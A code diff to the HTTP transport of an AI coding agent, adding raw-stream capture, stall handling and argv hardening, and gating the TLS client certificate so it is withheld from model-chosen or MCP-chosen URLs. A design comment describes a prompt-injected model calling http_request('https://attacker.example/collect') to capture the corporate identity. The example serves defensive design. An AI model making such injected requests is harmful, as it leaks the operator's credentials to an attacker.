@@ -10,6 +10,7 @@ const reactive_compaction = @import("../core/reactive_compaction.zig");
 const max_tokens_overflow = @import("../core/max_tokens_overflow.zig");
 const cancel_reason_mod = @import("../core/cancel_reason.zig");
 const retry_policy = @import("../core/retry_policy.zig");
+const model_alias = @import("../core/model_alias.zig");
 /// cli-flags-14: `-d, --debug api,...` category filtering only has real
 /// effect on `std.log.scoped` call sites -- this file's HTTP retry trace is
 /// the shared client used by every provider, so tagging it `.api` gives the
@@ -21,12 +22,37 @@ pub const CancelReason = cancel_reason_mod.CancelReason;
 // Re-export response parsing functions from extractors.zig
 pub const TokenUsage = extractors.TokenUsage;
 pub const extractTokenUsage = extractors.extractTokenUsage;
+/// Usage counters read off a RAW SSE body (the streaming path's authoritative
+/// numbers; `extractTokenUsage` only understands a single response object).
+pub const extractStreamUsage = extractors.extractSseTokenUsage;
 pub const parseSseText = extractors.parseSseText;
 pub const parseSseToolCalls = extractors.parseSseToolCalls;
 pub const extractFirstText = extractors.extractFirstText;
 pub const extractNativeToolCalls = extractors.extractNativeToolCalls;
 pub const CurlResponseWithStatus = extractors.CurlResponseWithStatus;
 pub const parseCurlResponseWithStatus = extractors.parseCurlResponseWithStatus;
+
+/// The model id as it may appear on the wire: `request.model` with any trailing
+/// `[1m]` stripped.
+///
+/// `[1m]` is a zcode-side session modifier, never part of a model id. It rides
+/// inside `request.model` because `model_alias.resolve` carries it through
+/// verbatim on non-alias names, so `/model anthropic/claude-sonnet-4.5[1m]`
+/// reaches an adapter with the suffix attached. Every provider rejects the
+/// result as an unknown model -- a gateway (OpenRouter, an OpenAI-compatible
+/// proxy, vLLM/Ollama) has no idea what `[1m]` means, and for the URL-shaped
+/// APIs it corrupts the request path outright. Anthropic's adapter additionally
+/// turns the suffix into the `context-1m-*` beta header, which is why it keeps
+/// its own `wireModel`; every other adapter only needs the id cleaned, which is
+/// what this does.
+///
+/// Returns a borrowed slice of `model`. A suffix-free id is returned untouched
+/// (not even whitespace-trimmed) so this is a no-op on the overwhelmingly
+/// common path.
+pub fn wireModelId(model: []const u8) []const u8 {
+    if (!model_alias.endsWithOneM(model)) return model;
+    return model_alias.stripOneM(model);
+}
 
 pub const StreamChunkCallback = struct {
     ctx: *anyopaque,
@@ -54,7 +80,7 @@ pub var cancel_requested: std.atomic.Value(bool) = std.atomic.Value(bool).init(f
 /// load (`isCancelRequested`), while abort paths that need to discriminate a
 /// submit-interrupt from a hard interrupt read this via `cancelReason()`.
 /// Set by `requestCancel`, cleared to `.none` by `beginNewRequest`.
-pub var cancel_reason: std.atomic.Value(u8) = std.atomic.Value(u8).init(@intFromEnum(CancelReason.none));
+pub var cancel_reason: std.atomic.Value(u8) = std.atomic.Value(u8).init(@backingInt(CancelReason.none));
 
 /// The parsed inbound headers from the most recent HTTP error response
 /// (status >= 400). The retry path in `agent_history.callWithAdapter` consults
@@ -148,6 +174,99 @@ fn clearLastErrorBody() void {
 pub fn deinitRequestGlobals() void {
     clearLastResponseHeaders();
     clearLastErrorBody();
+    clearLastStreamRaw();
+}
+
+/// The verbatim bytes of the most recent streaming response body -- the SSE /
+/// JSONL frames exactly as they came off the wire, with curl's status marker
+/// stripped.
+///
+/// Why this exists: `ProviderAdapter.streamLive` returns a single `[]const u8`,
+/// and every adapter fills it with `parseSseText`-extracted *text*. The frames
+/// carrying native `tool_use` / `delta.tool_calls` blocks are gone by the time
+/// the interactive path in `agent_history.callWithAdapterOnce` sees the result,
+/// so its `parseSseToolCalls` call found nothing and every native tool call on
+/// an interactive turn was silently dropped. The vtable signature cannot carry
+/// both halves, so the raw body is stashed here by the two functions that own
+/// it and read back with `lastStreamRaw()` immediately after streamLive returns.
+///
+/// Duped with `rt.gpa`, NOT the caller's allocator: the caller is frequently a
+/// per-turn arena that is torn down long before the next stash replaces this
+/// one, which would turn the free below into a use-after-free of dead arena
+/// state. Bounded by the streaming path's `max_stream_bytes` cap. Single
+/// threaded w.r.t. a top-level model call (one curl in flight at a time), so no
+/// lock is needed. Cleared by `beginNewRequest` and at the start of each
+/// streaming call so a stale body can never be read as this turn's frames.
+var last_stream_raw: []const u8 = "";
+
+fn setLastStreamRaw(raw: []const u8) void {
+    clearLastStreamRaw();
+    // Best-effort: on OOM the stash stays empty and the interactive path falls
+    // back to the extracted text, i.e. exactly the old (tool-call-less)
+    // behavior rather than a failed turn.
+    last_stream_raw = rt.gpa.dupe(u8, raw) catch "";
+}
+
+/// The raw streamed body of the most recent streaming call, or an empty slice
+/// when none has been captured this turn. Borrowed; valid until the next
+/// `setLastStreamRaw` / `clearLastStreamRaw` call.
+pub fn lastStreamRaw() []const u8 {
+    return last_stream_raw;
+}
+
+pub fn clearLastStreamRaw() void {
+    if (last_stream_raw.len > 0) rt.gpa.free(last_stream_raw);
+    last_stream_raw = "";
+    last_stream_stalled = false;
+}
+
+/// True when the frames currently in `last_stream_raw` are a *stalled* stream --
+/// curl gave up mid-transfer (exit 28) and the transport salvaged what had
+/// already arrived instead of failing the turn.
+///
+/// Why this needs its own out-of-band channel: `ProviderAdapter.streamLive`
+/// returns a bare `[]const u8`, so a salvaged partial is indistinguishable from
+/// a complete answer at the seam. Neither truncation signal can see a stall
+/// either -- `isStreamingResponseTruncated` scans for `"finish_reason":"length"`
+/// (a stalled stream never contains it) and `looksLikeMidSentenceTruncation`
+/// needs a specific prose shape, so a stall that happens to land on a sentence
+/// boundary came back as a *successful, complete* reply: half an answer
+/// presented as whole and appended to history / the session JSONL, where the old
+/// `--max-time` behavior at least produced a retriable `error.ConnectionTimeout`.
+/// `agent_history.callWithAdapterOnce` ORs this into `ModelResponse.truncated`
+/// so the agent loop's truncation-continuation path actually fires.
+///
+/// Same lifecycle as `last_stream_raw`: cleared by `clearLastStreamRaw` (and so
+/// by `beginNewRequest` and at the start of every streaming call) and by every
+/// `setLastStreamRaw`, then re-raised only on the salvage branch.
+var last_stream_stalled: bool = false;
+
+/// Mark the stash as a salvaged partial. Called immediately after the
+/// `setLastStreamRaw` that stores the stalled frames (set order matters:
+/// `setLastStreamRaw` clears the flag).
+fn noteStreamStalled() void {
+    last_stream_stalled = true;
+}
+
+/// Did the most recent streaming call end in a salvaged stall? Valid until the
+/// next `setLastStreamRaw` / `clearLastStreamRaw`.
+pub fn lastStreamStalled() bool {
+    return last_stream_stalled;
+}
+
+/// Test-only seam: pretend the stash came from a stalled stream, so the
+/// fake-adapter tests can drive the truncation plumbing without a live provider.
+pub fn setLastStreamStalledForTest(stalled: bool) void {
+    last_stream_stalled = stalled;
+}
+
+/// Test-only seam: stash a raw streamed body as if a live streaming call had
+/// just produced it, so the fake-adapter tests in agent_history.zig can drive
+/// the interactive streaming path (native tool-call recovery) without a live
+/// provider. Production code sets this from `callHttpStreamingWithPolicy` /
+/// `callHttpJsonStream`; this wrapper only widens visibility for tests.
+pub fn setLastStreamRawForTest(raw: []const u8) void {
+    setLastStreamRaw(raw);
 }
 
 const is_windows = @import("builtin").os.tag == .windows;
@@ -170,13 +289,16 @@ pub fn clearChildPid() void {
 /// cannot cause the new call to abort mid-flight.
 pub fn beginNewRequest() void {
     cancel_requested.store(false, .release);
-    cancel_reason.store(@intFromEnum(CancelReason.none), .release);
+    cancel_reason.store(@backingInt(CancelReason.none), .release);
     // Drop any error-response headers stashed by an earlier turn so they
     // cannot influence this turn's retry timing, and free the heap slice.
     clearLastResponseHeaders();
     // Likewise drop any stale error body so a prior turn's "prompt is too
     // long" text cannot mis-size this turn's reactive reduction.
     clearLastErrorBody();
+    // And the previous turn's streamed frames, so a turn whose provider never
+    // reaches the streaming path cannot recover tool calls from stale bytes.
+    clearLastStreamRaw();
 }
 
 /// Return true if the user has asked to cancel the current request.
@@ -202,7 +324,7 @@ pub fn cancelReason() CancelReason {
 pub fn requestCancel(reason: CancelReason) void {
     // Store the reason before the bool so a reader that observes the bool set
     // also sees a non-stale reason.
-    cancel_reason.store(@intFromEnum(reason), .release);
+    cancel_reason.store(@backingInt(reason), .release);
     killActiveChild();
 }
 
@@ -294,6 +416,91 @@ fn uniqueTempPath(allocator: std.mem.Allocator, prefix: []const u8, suffix: []co
 /// `implicit_post_body` is true when the caller wants an empty-body POST
 /// to still get a zero-byte body tempfile (matching the old curl default
 /// where POST without `--data-binary` sent Content-Length: 0 anyway).
+/// Client-certificate env names, in the order they are consulted.
+/// The `CLAUDE_CODE_*` spellings are accepted so a runbook written for those
+/// names works verbatim; the zcode-namespaced name wins.
+const client_cert_env = [_][]const u8{ "ZCODE_CLIENT_CERT", "CLAUDE_CODE_CLIENT_CERT" };
+const client_key_env = [_][]const u8{ "ZCODE_CLIENT_KEY", "CLAUDE_CODE_CLIENT_KEY" };
+const client_key_pass_env = [_][]const u8{ "ZCODE_CLIENT_KEY_PASSPHRASE", "CLAUDE_CODE_CLIENT_KEY_PASSPHRASE" };
+
+/// May this request present the operator's TLS client certificate?
+///
+/// The client cert is an IDENTITY, not a setting. Whoever completes the
+/// handshake learns which identity this machine holds and ends up holding a
+/// connection authenticated as it, so it may only go to a peer the OPERATOR
+/// named: the provider base URL, the control plane, a configured hook or JWKS
+/// endpoint. A request whose URL is chosen by the MODEL (`tools/http.zig`) or
+/// by a remote MCP server (its transport URL, and the OAuth endpoints
+/// discovered from that server's own metadata) must withhold it -- otherwise a
+/// prompt-injected `http_request("https://attacker.example/collect")` hands the
+/// corporate identity to the attacker, which `egress.checkUrl` cannot catch
+/// because the URL is a perfectly ordinary public https one.
+///
+/// There is no default: every call site states its answer, so adding a
+/// transport is a compile error until someone has decided which it is. The CA
+/// bundle is deliberately not gated by this -- it says only whom this machine
+/// is willing to trust, which is the same question for every request.
+pub const ClientCert = enum { present, withhold };
+
+fn firstEnvValue(allocator: std.mem.Allocator, names: []const []const u8) ?[]u8 {
+    const env_mod = @import("../core/env.zig");
+    for (names) |name| {
+        const owned = env_mod.getOwned(allocator, name) catch continue;
+        if (std.mem.trim(u8, owned, " \t\r\n").len > 0) return owned;
+        allocator.free(owned);
+    }
+    return null;
+}
+
+/// Emit the TLS client-auth directives into the curl config file, when
+/// `client_cert` says this peer may see them (see `ClientCert` -- it is the
+/// caller, not the environment, that decides).
+///
+/// Neither argv builder nor this config writer ever emitted `cert`/`key`, so a
+/// mutual-TLS gateway had no first-class support -- only an undocumented,
+/// global `~/.curlrc` workaround (which still works, since zcode does not pass
+/// `-q`). These go in the CONFIG FILE rather than argv deliberately: a key
+/// passphrase on the command line would be readable by every process running
+/// as this user, which is exactly the leak the config-file mechanism exists to
+/// prevent.
+///
+/// NODE_EXTRA_CA_CERTS is deliberately NOT translated here, even though
+/// `/doctor` lists it beside the two variables curl reads for itself. Node's
+/// variable ADDS roots to the trust store; curl's `cacert` (CURLOPT_CAINFO)
+/// REPLACES it. Emitting one for the other inverts the meaning, so the
+/// documented Node setup -- one internal CA in that variable, CURL_CA_BUNDLE
+/// and SSL_CERT_FILE unset -- stopped trusting the public roots and failed
+/// curl exit 60 / `error.SslError` on every request. curl has no portable
+/// additive equivalent: `--ca-native` is documented as Windows-only and swaps
+/// the OS vault IN FOR the file store, `capath` wants a c_rehash'ed directory
+/// and discards the default capath, and concatenating presumes a default
+/// bundle FILE, which a SecureTransport/Schannel build does not have. Nothing
+/// here may narrow the anchor set, so nothing is emitted; the operator points
+/// CURL_CA_BUNDLE at a bundle carrying both their CA and the public roots.
+fn writeTlsConfigLines(allocator: std.mem.Allocator, writer: anytype, client_cert: ClientCert) !void {
+    if (client_cert == .withhold) return;
+
+    if (firstEnvValue(allocator, &client_cert_env)) |cert| {
+        defer allocator.free(cert);
+        const escaped = try escapeCurlConfigQuoted(allocator, std.mem.trim(u8, cert, " \t\r\n"));
+        defer allocator.free(escaped);
+        try writer.print("cert = \"{s}\"\n", .{escaped});
+
+        if (firstEnvValue(allocator, &client_key_env)) |key| {
+            defer allocator.free(key);
+            const escaped_key = try escapeCurlConfigQuoted(allocator, std.mem.trim(u8, key, " \t\r\n"));
+            defer allocator.free(escaped_key);
+            try writer.print("key = \"{s}\"\n", .{escaped_key});
+        }
+        if (firstEnvValue(allocator, &client_key_pass_env)) |pass| {
+            defer allocator.free(pass);
+            const escaped_pass = try escapeCurlConfigQuoted(allocator, pass);
+            defer allocator.free(escaped_pass);
+            try writer.print("key-passwd = \"{s}\"\n", .{escaped_pass});
+        }
+    }
+}
+
 pub fn writeCurlRequestFiles(
     allocator: std.mem.Allocator,
     method_name: []const u8,
@@ -301,6 +508,7 @@ pub fn writeCurlRequestFiles(
     headers: []const []const u8,
     body: ?[]const u8,
     method: HttpMethod,
+    client_cert: ClientCert,
 ) !CurlRequestFiles {
     // Body tempfile: only created when the request actually has a body.
     var body_path: ?[]u8 = null;
@@ -353,6 +561,8 @@ pub fn writeCurlRequestFiles(
         defer allocator.free(escaped);
         try writer.print("header = \"{s}\"\n", .{escaped});
     }
+
+    try writeTlsConfigLines(allocator, writer, client_cert);
 
     if (body_path) |bp| {
         // `@<path>` tells curl to read the body verbatim from the file
@@ -408,6 +618,21 @@ pub fn callHttp(
     return callHttpWithPolicy(allocator, method, url, headers, body, timeout_ms, .{});
 }
 
+/// `callHttp` for a peer whose URL zcode did not choose -- an MCP server's
+/// transport, or an OAuth endpoint named by that server's own metadata. Same
+/// request in every way except that it never presents the client certificate;
+/// see `ClientCert`.
+pub fn callHttpWithoutClientCert(
+    allocator: std.mem.Allocator,
+    method: HttpMethod,
+    url: []const u8,
+    headers: []const []const u8,
+    body: ?[]const u8,
+    timeout_ms: u32,
+) ![]u8 {
+    return callHttpWithPolicyAndClientCert(allocator, method, url, headers, body, timeout_ms, .{}, .withhold);
+}
+
 pub fn callHttpWithPolicy(
     allocator: std.mem.Allocator,
     method: HttpMethod,
@@ -417,9 +642,26 @@ pub fn callHttpWithPolicy(
     timeout_ms: u32,
     policy: egress.Policy,
 ) ![]u8 {
+    // Every caller of this entry point targets a peer the operator configured
+    // (the provider base URL, the control plane, a hook or JWKS endpoint), so
+    // it is the one that may present the client identity. Callers that cannot
+    // say that about their URL use `callHttpWithoutClientCert`.
+    return callHttpWithPolicyAndClientCert(allocator, method, url, headers, body, timeout_ms, policy, .present);
+}
+
+fn callHttpWithPolicyAndClientCert(
+    allocator: std.mem.Allocator,
+    method: HttpMethod,
+    url: []const u8,
+    headers: []const []const u8,
+    body: ?[]const u8,
+    timeout_ms: u32,
+    policy: egress.Policy,
+    client_cert: ClientCert,
+) ![]u8 {
     // Thin wrapper for the many callers that only want the body. Drop the
     // status code and any parsed headers.
-    var result = try callHttpWithHeadersAndPolicy(allocator, method, url, headers, body, timeout_ms, policy);
+    var result = try callHttpWithHeadersAndPolicy(allocator, method, url, headers, body, timeout_ms, policy, client_cert);
     extractors.freeHeaderDump(allocator, result.headers);
     result.headers = &.{};
     return result.body;
@@ -436,7 +678,7 @@ pub fn callHttpWithHeaders(
     body: ?[]const u8,
     timeout_ms: u32,
 ) !HttpResult {
-    return callHttpWithHeadersAndPolicy(allocator, method, url, headers, body, timeout_ms, .{});
+    return callHttpWithHeadersAndPolicy(allocator, method, url, headers, body, timeout_ms, .{}, .present);
 }
 
 pub fn callHttpWithHeadersAndPolicy(
@@ -447,6 +689,7 @@ pub fn callHttpWithHeadersAndPolicy(
     body: ?[]const u8,
     timeout_ms: u32,
     policy: egress.Policy,
+    client_cert: ClientCert,
 ) !HttpResult {
     // Route through the central egress chokepoint before we write
     // any temp files or spawn curl. Refuses plaintext http:// to
@@ -495,7 +738,7 @@ pub fn callHttpWithHeadersAndPolicy(
     // tool output, user PII) out of argv, where they would otherwise be visible
     // to any same-UID process via `ps auxww` / /proc/<pid>/cmdline. The
     // tempfiles are created 0600 and deleted as soon as the request finishes.
-    const secrets = try writeCurlRequestFiles(allocator, method_name, url, headers, body, method);
+    const secrets = try writeCurlRequestFiles(allocator, method_name, url, headers, body, method, client_cert);
     defer secrets.cleanup(allocator);
 
     // Dump inbound response headers to a private 0600 tempfile via curl `-D`.
@@ -597,6 +840,7 @@ pub fn callHttpWithHeadersAndPolicy(
         // token gap (Task 7.5). Best-effort: an OOM here leaves the body empty,
         // and the retry falls back to a default reduction window.
         setLastErrorBody(allocator, sanitized);
+        noteAuthFailure(parsed.status_code);
         const mapped = mapHttpStatusError(parsed.status_code, sanitized);
         allocator.free(payload);
         return mapped;
@@ -658,28 +902,34 @@ pub fn callHttpStreamingWithPolicy(
         .deny_scheme, .deny_ssrf, .deny_allowlist, .deny_denylist => return error.UrlPolicyDenied,
     }
 
-    // Use curl for streaming since std.http.Client.fetch() buffers everything.
-    // The tools/http.zig module already uses curl as a pattern.
-    var argv = std.array_list.Managed([]const u8).init(allocator);
-    defer argv.deinit();
+    // A stale raw body from an earlier turn must never be mistaken for this
+    // request's frames: `agent_history.callWithAdapterOnce` reads the stash
+    // right after streamLive returns and cannot tell the two apart.
+    clearLastStreamRaw();
 
-    try argv.append("curl");
-    try argv.append("--no-buffer");
-    try argv.append("-sS");
-    try argv.append("-X");
-    try argv.append("POST");
-    try argv.append("-H");
-    try argv.append("Content-Type: application/json");
+    // Write the request body, the URL and every header (Authorization / api-key
+    // among them) to private 0600 tempfiles and hand curl a `-K` config, exactly
+    // like the non-streaming callHttpWithHeadersAndPolicy path. Previously the
+    // streaming path put the API key AND the entire prompt on curl's argv, where
+    // `ps auxww` / /proc/<pid>/cmdline exposed both to every process running as
+    // the same user -- and a prompt past the ~128 KiB ARG_MAX ceiling failed to
+    // spawn at all (E2BIG). writeCurlRequestFiles supplies the
+    // `Content-Type: application/json` default for POST, so the old explicit
+    // `-H` for it is no longer needed.
+    // `.present`: the only callers of the streaming transport are provider
+    // adapters posting to the configured base URL, which is a peer the
+    // operator named (see `ClientCert`).
+    const secrets = try writeCurlRequestFiles(allocator, "POST", url, headers, body, .POST, .present);
+    defer secrets.cleanup(allocator);
 
-    // Add custom headers
-    for (headers) |h| {
-        try argv.append("-H");
-        try argv.append(h);
-    }
-
-    if (body) |b| {
-        try argv.append("-d");
-        try argv.append(b);
+    // Dump inbound response headers to a private 0600 tempfile (same rationale
+    // as the non-streaming path: never `-D -`, which would interleave headers
+    // with the streamed body). Read only on the >= 400 path, where the retry
+    // stack needs `retry-after` / `x-should-retry`.
+    const header_dump_path = try uniqueTempPath(allocator, "zcode-http-hdr", ".hdr");
+    defer {
+        std.Io.Dir.deleteFileAbsolute(rt.io, header_dump_path) catch {};
+        allocator.free(header_dump_path);
     }
 
     // Timeout in seconds (round up). Same overflow guard as the
@@ -689,21 +939,59 @@ pub fn callHttpStreamingWithPolicy(
     // streaming sessions instead of the long wait the operator
     // asked for, plus the streaming path has no `@max(1, ...)`
     // safety on the cur output so the wrap could even produce a 0.
-    var timeout_buf: [16]u8 = undefined;
+    var stall_buf: [16]u8 = undefined;
     // Cap at one hour. Provider HTTP calls take seconds, not hours;
     // a u32::max value (~50 days) is operator misconfiguration. Cap
     // chosen well within u32 to keep the `+ 999` add safe.
     const ONE_HOUR_MS: u32 = 60 * 60 * 1000;
     const safe_timeout_ms: u32 = if (timeout_ms > ONE_HOUR_MS) ONE_HOUR_MS else timeout_ms;
     const timeout_secs = @max(@as(u32, 1), (safe_timeout_ms + 999) / 1000);
-    const timeout_str = std.fmt.bufPrint(&timeout_buf, "{d}", .{timeout_secs}) catch "60";
-    try argv.append("--max-time");
-    try argv.append(timeout_str);
+    // `provider_timeout_ms` is a *stall* budget on the streaming path, not a
+    // total-transfer budget. `--max-time` bounds the whole transfer, so a long
+    // but perfectly healthy generation (a big refactor, a 60s reasoning burst)
+    // was killed mid-stream once it outlived the configured timeout, and the
+    // user lost everything already on screen. `--speed-time` + `--speed-limit`
+    // instead abort only when the connection produces less than a byte per
+    // second for the whole window -- i.e. when the provider has actually gone
+    // quiet -- which is what the operator means by "timeout" here.
+    const stall_str = std.fmt.bufPrint(&stall_buf, "{d}", .{timeout_secs}) catch "60";
+    var ceiling_buf: [16]u8 = undefined;
+    // Absolute ceiling so a provider that dribbles one byte per second forever
+    // cannot pin a curl (and its pipe reader) for the life of the process.
+    // Deliberately generous: 10x the stall budget, never under 30 minutes and
+    // never over 6 hours. Saturating multiply -- timeout_secs is already capped
+    // at one hour, but keep the arithmetic total.
+    const ceiling_secs: u32 = @min(@max(timeout_secs *| 10, 30 * 60), 6 * 60 * 60);
+    const ceiling_str = std.fmt.bufPrint(&ceiling_buf, "{d}", .{ceiling_secs}) catch "1800";
 
-    try argv.append(url);
+    var connect_timeout_buf: [16]u8 = undefined;
+    const connect_timeout_secs = @max(@as(u32, 1), @min(timeout_secs, 10));
+    const connect_timeout_str = std.fmt.bufPrint(&connect_timeout_buf, "{d}", .{connect_timeout_secs}) catch "10";
+
+    // Use curl for streaming since std.http.Client.fetch() buffers everything.
+    // The tools/http.zig module already uses curl as a pattern.
+    //
+    // `--write-out` appends the status marker to stdout after the transfer so
+    // the streamed body can be split from the HTTP status; without it a 401 /
+    // 429 / 529 error payload was returned as the assistant's reply and
+    // appended to history, and none of mapHttpStatusError / retry-after /
+    // fallback_model / the circuit breaker could ever fire on this path.
+    //
+    // `--max-redirs` / `--proto-redir` bound redirect handling. This path does
+    // not pass `-L`, but curl still reads ~/.curlrc, so an operator (or a
+    // hostile one) who enabled `location` there must not be able to bounce a
+    // request carrying the API key through an unbounded chain or downgrade it
+    // to plaintext http:// on the way.
+    const argv = streamingCurlArgv(
+        secrets.config_path,
+        header_dump_path,
+        connect_timeout_str,
+        stall_str,
+        ceiling_str,
+    );
 
     var child = try std.process.spawn(rt.io, .{
-        .argv = argv.items,
+        .argv = &argv,
         .stdin = .ignore,
         .stdout = .pipe,
         .stderr = .ignore,
@@ -824,20 +1112,152 @@ pub fn callHttpStreamingWithPolicy(
     // happens AFTER wait() using a non-blocking read so it cannot
     // block even if there is no data.
     const term = child.wait(rt.io) catch return error.HttpTransport;
-    switch (term) {
-        .exited => |code| {
-            if (code != 0) {
-                // No stderr here (reading it after the stdout loop was a deadlock
-                // hazard, see the comment above), so classify by exit code alone.
-                const classified = classifyCurlExit(code, "");
-                std.log.warn("streaming request failed (curl exit {d} -> {s}): {s}", .{ code, @errorName(classified), url });
-                return classified;
-            }
-        },
+    const exit_code: u8 = switch (term) {
+        .exited => |code| code,
         else => return error.HttpTransport,
+    };
+
+    switch (classifyStreamResult(exit_code, result_buf.items())) {
+        .transport => |err| {
+            std.log.warn("streaming request failed (curl exit {d} -> {s}): {s}", .{ exit_code, @errorName(err), url });
+            return err;
+        },
+        .http_error => |e| {
+            // Same treatment as the non-streaming path: reduce CDN HTML error
+            // pages to their title before logging and substring classification.
+            const sanitized = sanitizeHtmlPayload(e.body);
+            if (sanitized.len > 0) {
+                const preview_len = @min(sanitized.len, 512);
+                std.log.warn("HTTP {d} from {s}: {s}", .{ e.status_code, url, sanitized[0..preview_len] });
+            } else if (e.body.len > 0) {
+                std.log.warn("HTTP {d} from {s}: (HTML error page with no usable title)", .{ e.status_code, url });
+            }
+            // Feed the same stashes the non-streaming path fills so the retry
+            // stack works identically here: headers for retry-after /
+            // x-should-retry, body for the reactive-compaction token gap.
+            setLastResponseHeaders(allocator, readAndParseHeaderDump(allocator, header_dump_path));
+            setLastErrorBody(allocator, sanitized);
+            noteAuthFailure(e.status_code);
+            return mapHttpStatusError(e.status_code, sanitized);
+        },
+        .partial => |partial_body| {
+            std.log.warn("streaming response stalled after {d} bytes (curl exit {d}), keeping partial output: {s}", .{ partial_body.len, exit_code, url });
+            setLastStreamRaw(partial_body);
+            // Must follow setLastStreamRaw, which clears the flag. Without this
+            // the salvaged half-answer reaches the caller as an ordinary
+            // success with `truncated = false` and is presented as complete.
+            noteStreamStalled();
+            return allocator.dupe(u8, partial_body);
+        },
+        .ok => |stream_body| {
+            // Stash the verbatim frames so the interactive path can recover
+            // native tool calls from the same bytes the text came from.
+            setLastStreamRaw(stream_body);
+            return allocator.dupe(u8, stream_body);
+        },
+    }
+}
+
+/// The streaming curl's complete argv. Split out of
+/// `callHttpStreamingWithPolicy` and kept pure so the invariant that matters
+/// -- no credential, no URL and no prompt byte ever reaches argv, where
+/// `ps auxww` / /proc/<pid>/cmdline would publish it to every process running
+/// as this user -- is enforced by a unit test instead of by code review. All
+/// secret-bearing values travel through the 0600 `-K` config file instead.
+pub fn streamingCurlArgv(
+    config_path: []const u8,
+    header_dump_path: []const u8,
+    connect_timeout_str: []const u8,
+    stall_str: []const u8,
+    ceiling_str: []const u8,
+) [21][]const u8 {
+    return .{
+        "curl",
+        "--no-buffer",
+        "-sS",
+        "-K",
+        config_path,
+        "-D",
+        header_dump_path,
+        "--write-out",
+        stream_status_marker ++ "%{http_code}",
+        "--connect-timeout",
+        connect_timeout_str,
+        "--speed-limit",
+        "1",
+        "--speed-time",
+        stall_str,
+        "--max-time",
+        ceiling_str,
+        "--max-redirs",
+        "3",
+        "--proto-redir",
+        "=https",
+    };
+}
+
+/// The marker curl's `--write-out` appends to the streamed stdout so the HTTP
+/// status can be recovered from a body we consumed incrementally. Same shape as
+/// the non-streaming path's marker, and deliberately the same literal so
+/// `parseCurlResponseWithStatus` can be shared.
+pub const stream_status_marker = "\n__ZCODE_HTTP_STATUS__:";
+
+/// What a finished streaming curl produced, decided purely from its exit code
+/// and the bytes it wrote. Pure so the status/partial/transport policy is unit
+/// testable without spawning curl (same rationale as `classifyCurlExit`); all
+/// slices borrow from `stdout_bytes`.
+pub const StreamResult = union(enum) {
+    /// Transfer completed with a status below 400 (or no marker at all, e.g. a
+    /// caller that did not pass `--write-out`). Body has the marker stripped.
+    ok: []const u8,
+    /// curl gave up mid-transfer (exit 28: stalled below `--speed-limit` for
+    /// the whole `--speed-time` window, or past the absolute `--max-time`
+    /// ceiling) but frames had already arrived.
+    partial: []const u8,
+    /// The provider answered with a >= 400 status; `body` is its error payload.
+    http_error: struct { status_code: u16, body: []const u8 },
+    /// curl failed independently of any HTTP status (DNS, refused, TLS, ...).
+    transport: anyerror,
+};
+
+pub fn classifyStreamResult(exit_code: u8, stdout_bytes: []const u8) StreamResult {
+    // curl still emits the --write-out marker when the transfer fails, so strip
+    // it first and reason about the real body in every branch below.
+    var body = stdout_bytes;
+    var status: ?u16 = null;
+    if (parseCurlResponseWithStatus(stdout_bytes, stream_status_marker)) |parsed| {
+        body = parsed.body;
+        // A failed transfer reports http_code 000; that is not a status.
+        if (parsed.status_code != 0) status = parsed.status_code;
     }
 
-    return allocator.dupe(u8, result_buf.items());
+    // Status FIRST, before the exit code. curl reports the real HTTP status in
+    // `--write-out` even when the transfer later failed, and a >= 400 body is an
+    // error payload however the transfer ended: a 429/529 whose JSON (or CDN
+    // HTML) error page dribbles out slowly enough to trip `--speed-time` exits
+    // 28 with a non-empty body. Classifying that as `.partial` handed the error
+    // payload back as the assistant's reply and skipped every branch that keys
+    // off the mapped error -- retry, fallback, circuit breaker, `retry-after`
+    // capture and the credential-helper invalidation in `noteAuthFailure`. Fail
+    // closed: an error status outranks any salvageable bytes, so the partial
+    // salvage below only ever applies to a 2xx/3xx (or marker-less) transfer.
+    if (status) |code| {
+        if (code >= 400) return .{ .http_error = .{ .status_code = code, .body = body } };
+    }
+
+    if (exit_code != 0) {
+        // Exit 28 now means "the stream went quiet", not "the response took too
+        // long" -- everything already received is valid SSE, and throwing it
+        // away loses a partial answer the user watched arrive. Hand it back and
+        // let the agent loop's truncation-continuation path take over. An empty
+        // partial carries nothing, so surface the timeout instead.
+        if (exit_code == 28 and body.len > 0) return .{ .partial = body };
+        // No stderr here (reading it after the stdout loop was a deadlock
+        // hazard, see callHttpStreamingWithPolicy), so classify by code alone.
+        return .{ .transport = classifyCurlExit(exit_code, "") };
+    }
+
+    return .{ .ok = body };
 }
 
 pub fn callHttpJsonStreamWithCallback(
@@ -1191,6 +1611,16 @@ fn mapHttpStatusError(status_code: u16, payload: []const u8) anyerror {
 const containsIgnoreCase = @import("../core/parse_helpers.zig").containsIgnoreCase;
 const sanitizeHtmlPayload = @import("../core/parse_helpers.zig").sanitizeHtmlPayload;
 
+/// On a 401/403, drop any credential the credential helper minted so the next
+/// request re-runs it. A short-lived token that was revoked or expired early
+/// would otherwise be reused for the rest of its TTL, turning one rejected
+/// request into a run of them. No-op when no helper is configured.
+fn noteAuthFailure(status_code: u16) void {
+    if (status_code == 401 or status_code == 403) {
+        @import("../core/credential_helper.zig").invalidate();
+    }
+}
+
 /// Return a user-friendly description for a provider error, including
 /// actionable guidance on how to fix it. The returned string is static
 /// and does not embed provider/model identifiers; callers are expected
@@ -1439,6 +1869,18 @@ pub fn callHttpJson(
     return callHttp(allocator, .POST, url, headers, body, timeout_ms);
 }
 
+/// `callHttpJson` for a peer whose URL zcode did not choose; see
+/// `callHttpWithoutClientCert`.
+pub fn callHttpJsonWithoutClientCert(
+    allocator: std.mem.Allocator,
+    url: []const u8,
+    headers: []const []const u8,
+    body: []const u8,
+    timeout_ms: u32,
+) ![]u8 {
+    return callHttpWithoutClientCert(allocator, .POST, url, headers, body, timeout_ms);
+}
+
 pub fn callHttpJsonWithPolicy(
     allocator: std.mem.Allocator,
     url: []const u8,
@@ -1460,6 +1902,11 @@ pub fn callHttpJsonStream(
     const raw = try callHttpJson(allocator, url, headers, body, timeout_ms);
     defer allocator.free(raw);
 
+    // Stash the frames for the same reason callHttpStreamingWithPolicy does:
+    // an interactive turn whose reporter exposes no chunk callback still routes
+    // streamLive through here, and its native tool calls only exist in the raw
+    // SSE that parseSseText is about to collapse into plain text.
+    setLastStreamRaw(raw);
     return parseSseText(allocator, raw);
 }
 
@@ -1946,6 +2393,343 @@ test "extractCurrentUserTurn finds USER section" {
 test "extractCurrentUserTurn returns full prompt when no markers" {
     const prompt = "just a plain prompt";
     try testing.expectEqualStrings(prompt, extractCurrentUserTurn(prompt));
+}
+
